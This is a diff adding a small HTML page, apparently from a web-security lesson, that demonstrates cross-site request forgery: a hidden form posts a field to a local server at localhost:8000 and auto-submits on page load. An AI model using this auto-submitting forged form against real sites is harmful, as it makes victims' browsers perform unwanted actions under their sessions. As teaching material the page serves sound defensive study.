@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1>Sketchy website</h1>
+
+    <form action="http://localhost:8000/"
+        method="POST">
+
+        <input type="hidden"
+            name="title"
+            value="CSRF attack!!">
+
+    </form>
+
+    <script>
+        document.forms[0].submit();
+    </script>
+</body>
+</html>
